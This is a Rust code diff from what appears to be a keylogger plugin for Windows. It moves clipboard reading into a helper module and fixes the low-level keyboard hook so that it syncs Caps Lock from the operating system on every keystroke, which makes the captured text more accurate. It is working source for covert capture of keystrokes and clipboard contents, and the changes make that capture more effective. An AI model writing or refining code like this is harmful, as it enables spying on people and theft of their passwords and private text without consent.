@@ -63,48 +63,7 @@ static LAST_CLIPBOARD_HASH: std::sync::atomic::AtomicU64 = std::sync::atomic::At
 
 #[cfg(windows)]
 fn get_clipboard_text_win32() -> Option<String> {
-    use windows::Win32::Foundation::{HGLOBAL, HWND};
-    use windows::Win32::System::DataExchange::{CloseClipboard, GetClipboardData, OpenClipboard};
-    use windows::Win32::System::Memory::{GlobalLock, GlobalSize, GlobalUnlock};
-
-    unsafe {
-        if OpenClipboard(HWND(0)).is_err() {
-            return None;
-        }
-
-        let format_unicode = 13u32; // CF_UNICODETEXT
-        let handle_res = GetClipboardData(format_unicode);
-
-        let handle = match handle_res {
-            Ok(h) if !h.is_invalid() => h,
-            _ => {
-                let _ = CloseClipboard();
-                return None;
-            }
-        };
-
-        let ptr = GlobalLock(HGLOBAL(handle.0 as *mut _));
-        if ptr.is_null() {
-            let _ = CloseClipboard();
-            return None;
-        }
-
-        let max_bytes = GlobalSize(HGLOBAL(handle.0 as *mut _));
-        let max_len = max_bytes / 2; // UTF-16 chars
-        let mut len = 0;
-        let ptr_u16 = ptr as *const u16;
-        while len < max_len && *ptr_u16.add(len) != 0 {
-            len += 1;
-        }
-
-        let slice = std::slice::from_raw_parts(ptr_u16, len);
-        let text = String::from_utf16_lossy(slice);
-
-        let _ = GlobalUnlock(HGLOBAL(handle.0 as *mut _));
-        let _ = CloseClipboard();
-
-        Some(text)
-    }
+    crate::sys::clipboard::get_clipboard_text_win32().ok()
 }
 
 #[cfg(windows)]
@@ -467,9 +426,10 @@ impl KeyloggerPlugin {
             let kbd_struct = &*(lparam.0 as *const KBDLLHOOKSTRUCT);
             let vk_code = kbd_struct.vkCode;
             
-            if vk_code == 0x14 {
-                CAPS_LOCK_TOGGLED.fetch_xor(1, Ordering::Relaxed);
-            }
+            // Sync Caps Lock state from the OS on every keystroke to prevent desync
+            // (e.g. if Caps Lock was toggled while the hook wasn't installed)
+            let real_caps = (GetKeyState(0x14) & 1) as u8;
+            CAPS_LOCK_TOGGLED.store(real_caps, Ordering::Relaxed);
             
             let mut key_state = [0u8; 256];
             let _ = GetKeyboardState(&mut key_state);
@@ -477,7 +437,7 @@ impl KeyloggerPlugin {
             key_state[0x10] = (GetAsyncKeyState(0x10) >> 8) as u8; // VK_SHIFT
             key_state[0x11] = (GetAsyncKeyState(0x11) >> 8) as u8; // VK_CONTROL
             key_state[0x12] = (GetAsyncKeyState(0x12) >> 8) as u8; // VK_MENU (Alt)
-            key_state[0x14] = CAPS_LOCK_TOGGLED.load(Ordering::Relaxed); // VK_CAPITAL (Caps Lock)
+            key_state[0x14] = real_caps; // VK_CAPITAL (Caps Lock) — from OS state
             
             let scan_code = MapVirtualKeyW(vk_code, MAPVK_VK_TO_VSC);
             let mut char_buffer = [0u16; 5];
